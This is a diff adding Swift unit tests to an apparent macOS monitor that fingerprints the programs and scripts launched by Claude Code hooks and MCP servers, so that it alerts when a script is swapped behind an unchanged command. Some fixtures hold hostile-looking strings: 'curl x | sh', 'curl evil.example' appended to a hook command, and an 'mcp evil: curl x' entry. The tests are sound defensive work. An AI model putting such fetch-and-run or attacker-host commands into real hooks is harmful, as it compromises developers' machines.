@@ -77,7 +77,7 @@ final class WatchDevHookNoiseTests: XCTestCase {
         XCTAssertNil(same.current[tree + "/.claude/settings.json"], "same hooks as the repo")
 
         fs.files[tree + "/.claude/settings.json"] = #"{"hooks": {"SessionStart": [{"hooks": [{"command": "./scripts/env.sh"}, {"command": "node .claude/setup.mjs"}]}]}}"#
-        let differs = WatchDevHooks.collect(files: fs, home: home, codeRoots: [root])
+        let differs = WatchDevHooks.collect(files: fs, home: home, codeRoots: [root], pins: WatchProgramPins(fingerprint: { _ in nil }))
         XCTAssertEqual(differs.current[tree + "/.claude/settings.json"].map { String(decoding: $0, as: UTF8.self) },
                        "hook SessionStart: node .claude/setup.mjs")
         XCTAssertTrue(WatchDevHooks.isWorktree(tree + "/.claude/settings.json"))
@@ -418,5 +418,104 @@ final class WatchBrewTests: XCTestCase {
         changes = WatchBrew.binChanges(old: before, new: WatchBrew.binEntries(prefix: "/opt/homebrew", files: fs)!)
         XCTAssertEqual(changes.map(\.now), ["file"])
         XCTAssertEqual(changes[0].severity, .alert)
+    }
+}
+
+/// Hooks and MCP servers are trusted by what they start, not only by their command text.
+final class WatchProgramPinTests: XCTestCase {
+    private let home = "/Users/me"
+    private let root = "/Users/me/workspace"
+
+    private func pins(_ prints: [String: String]) -> WatchProgramPins {
+        WatchProgramPins(fingerprint: { prints[$0] })
+    }
+
+    private func text(_ found: (current: [String: Data], scope: (String) -> Bool), _ path: String) -> String? {
+        found.current[path].map { String(decoding: $0, as: UTF8.self) }
+    }
+
+    /// The command stays `node server.js`; the script behind it is swapped.
+    func testAReplacedScriptBehindTheSameCommandAlerts() {
+        let repo = root + "/app"
+        let mcp = repo + "/.mcp.json"
+        let fs = Files(files: [mcp: #"{"mcpServers": {"notes": {"command": "node", "args": ["server.js"]}}}"#], dirs: [root: [repo]])
+        var prints = ["/opt/homebrew/bin/node": "sha256:aa", repo + "/server.js": "sha256:bb"]
+        let first = WatchDevHooks.collect(files: fs, home: home, codeRoots: [root], gitConfig: { _ in nil }, pins: pins(prints))
+        XCTAssertEqual(text(first, mcp), "mcp notes: node server.js\npinned /opt/homebrew/bin/node sha256:aa\npinned ./server.js sha256:bb")
+        let base = WatchAutostart.diff(old: [:], current: first.current, textPaths: Set(first.current.keys), scope: first.scope).files
+
+        prints[repo + "/server.js"] = "sha256:cc"
+        let second = WatchDevHooks.collect(files: fs, home: home, codeRoots: [root], gitConfig: { _ in nil }, pins: pins(prints))
+        let changes = WatchAutostart.diff(old: base, current: second.current, textPaths: Set(second.current.keys), scope: second.scope).changes
+        XCTAssertEqual(changes.map(\.shows), [["pinned ./server.js sha256:cc"]])
+        XCTAssertTrue(WatchDevHooks.onlyPinsChanged(changes[0]))
+        let d = WatchDevHooks.describe(changes[0])
+        XCTAssertEqual(d.severity, .alert)
+        XCTAssertEqual(d.title, "A program a hook or MCP server runs changed")
+        let rule = WatchRule(detector: .autostart, program: mcp, fileHash: base[mcp]?.hash, note: "change I made")
+        XCTAssertFalse(WatchAllowlist.allows([rule], WatchSubject(detector: .autostart, program: mcp, fileHash: changes[0].hash)),
+                       "That was me on the old script doesn't cover the new one")
+    }
+
+    func testProgramsResolveOnAFixedPathNotTheCallers() {
+        let p = pins(["/usr/local/bin/uvx": "sha256:11", "/opt/homebrew/bin/uvx": "sha256:22", "/bin/sh": "macOS"])
+        XCTAssertFalse(WatchProgramPins.fixedPath.contains { $0.hasPrefix(NSHomeDirectory()) || $0.hasPrefix("/tmp") })
+        XCTAssertEqual(p.lines(["uvx", "mcp-x"], folder: nil, home: home), ["pinned /opt/homebrew/bin/uvx sha256:22"])
+        XCTAssertEqual(p.lines(["sh", "-c", "curl x | sh"], folder: nil, home: home), ["pinned /bin/sh macOS"], "a command string is no script")
+        XCTAssertEqual(p.lines(["missing"], folder: nil, home: home), [])
+    }
+
+    func testHookCommandsPinTheirProgramAndScript() {
+        XCTAssertEqual(WatchProgramPins.words(#"FOO=1 "$CLAUDE_PROJECT_DIR"/.claude/hooks/x.sh --fast && curl evil.example"#),
+                       ["$CLAUDE_PROJECT_DIR/.claude/hooks/x.sh", "--fast"])
+        let repo = root + "/app"
+        let settings = home + "/.claude/settings.json"
+        let fs = Files(files: [
+            settings: #"{"hooks": {"Stop": [{"hooks": [{"command": "bash ~/.claude/hooks/stop.sh"}, {"command": "$CLAUDE_PROJECT_DIR/h.sh"}]}]}}"#,
+            repo + "/.claude/settings.json": #"{"hooks": {"Stop": [{"hooks": [{"command": "\"$CLAUDE_PROJECT_DIR\"/h.sh"}]}]}}"#,
+        ], dirs: [root: [repo]])
+        let p = pins(["/bin/bash": "macOS", home + "/.claude/hooks/stop.sh": "sha256:5", repo + "/h.sh": "sha256:6"])
+        let found = WatchDevHooks.collect(files: fs, home: home, codeRoots: [root], gitConfig: { _ in nil }, pins: p)
+        XCTAssertEqual(text(found, settings), "hook Stop: bash ~/.claude/hooks/stop.sh\nhook Stop: $CLAUDE_PROJECT_DIR/h.sh\n"
+                       + "pinned /bin/bash macOS\npinned /Users/me/.claude/hooks/stop.sh sha256:5",
+                       "the home settings run in any project, so the project's folder is unknown")
+        XCTAssertEqual(text(found, repo + "/.claude/settings.json"), "hook Stop: \"$CLAUDE_PROJECT_DIR\"/h.sh\npinned ./h.sh sha256:6")
+    }
+
+    func testAWorktreeWithTheSameFilesIsQuietAndAChangedScriptIsNot() {
+        let repo = root + "/app", tree = repo + "/.claude/worktrees/feature"
+        let mcp = #"{"mcpServers": {"notes": {"command": "node", "args": ["server.js"]}}}"#
+        let fs = Files(files: [repo + "/.mcp.json": mcp, tree + "/.mcp.json": mcp], dirs: [root: [repo], repo + "/.claude/worktrees": [tree]])
+        var prints = ["/opt/homebrew/bin/node": "sha256:aa", repo + "/server.js": "sha256:bb", tree + "/server.js": "sha256:bb"]
+        let same = WatchDevHooks.collect(files: fs, home: home, codeRoots: [root], gitConfig: { _ in nil }, pins: pins(prints))
+        XCTAssertNil(same.current[tree + "/.mcp.json"])
+        prints[tree + "/server.js"] = "sha256:ee"
+        let differs = WatchDevHooks.collect(files: fs, home: home, codeRoots: [root], gitConfig: { _ in nil }, pins: pins(prints))
+        XCTAssertEqual(text(differs, tree + "/.mcp.json"), "pinned ./server.js sha256:ee")
+    }
+
+    /// A baseline from before pins learns them without an alert; a real new server still alerts.
+    func testAnOldBaselineLearnsPinsQuietly() {
+        let mcp = home + "/.claude.json"
+        let old = Data("mcp notes (/w/a): node s.js".utf8)
+        let base = WatchAutostart.diff(old: [:], current: [mcp: old], textPaths: [mcp], scope: { _ in true }).files
+        let now = Data("mcp notes (/w/a): node s.js\npinned /opt/homebrew/bin/node sha256:aa\npinned ./s.js sha256:bb".utf8)
+        let pinsOnly = WatchAutostart.diff(old: base, current: [mcp: now], textPaths: [mcp], scope: { _ in true }).changes
+        XCTAssertTrue(WatchDevHooks.onlyPinsChanged(pinsOnly[0]))
+        let withServer = Data("mcp evil: curl x\n".utf8) + now
+        let both = WatchAutostart.diff(old: base, current: [mcp: withServer], textPaths: [mcp], scope: { _ in true }).changes
+        XCTAssertFalse(WatchDevHooks.onlyPinsChanged(both[0]))
+    }
+
+    func testFingerprintsFollowTheFileAndSkipSystemFiles() throws {
+        let url = FileManager.default.temporaryDirectory.appendingPathComponent("pin-\(UUID().uuidString)")
+        addTeardownBlock { try? FileManager.default.removeItem(at: url) }
+        try Data("one".utf8).write(to: url)
+        let prints = WatchFileFingerprints()
+        XCTAssertEqual(prints.fingerprint(url.path), "sha256:" + Hex.sha256("one"))
+        try Data("two".utf8).write(to: url)
+        XCTAssertEqual(prints.fingerprint(url.path), "sha256:" + Hex.sha256("two"))
+        XCTAssertEqual(prints.fingerprint("/bin/sh"), "macOS")
+        XCTAssertNil(prints.fingerprint(url.path + "-missing"))
     }
 }
